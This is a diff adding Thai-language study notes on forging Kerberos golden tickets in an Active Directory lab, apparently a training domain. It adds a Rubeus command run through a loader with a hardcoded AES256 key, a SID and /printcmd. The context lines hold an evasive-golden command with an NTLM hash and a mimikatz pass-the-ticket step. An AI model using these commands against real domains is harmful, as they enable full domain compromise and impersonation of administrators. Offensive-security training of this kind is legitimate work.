@@ -30,6 +30,16 @@ Rubeus.exe golden /user:Administrator /domain:corp.local /sid:S-1-5-21-xxxxxxxxx
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-golden /ntlm:b205f1ca05bedace801893d6aa5aca27 /sid:S-1-5-21-719815819-3726368948-3917688648 /user:DCORP-MSSQL$ /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 ```
 
+```powershell
+# Generate คำสั่งแบบ opsec-friendly ก่อน
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe ^
+-args golden /aes256:154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848 ^
+/sid:S-1-5-21-719815819-3726368948-3917688648 ^
+/ldap /user:Administrator /printcmd
+
+# แล้ว Rubeus จะ print คำสั่งออกมาพร้อมใช้เลย ก็แค่ copy ไปรัน
+```
+
 **นำตั๋วไปใช้**
 ```powershell
 mimikatz # kerberos::ptt golden.kirbi
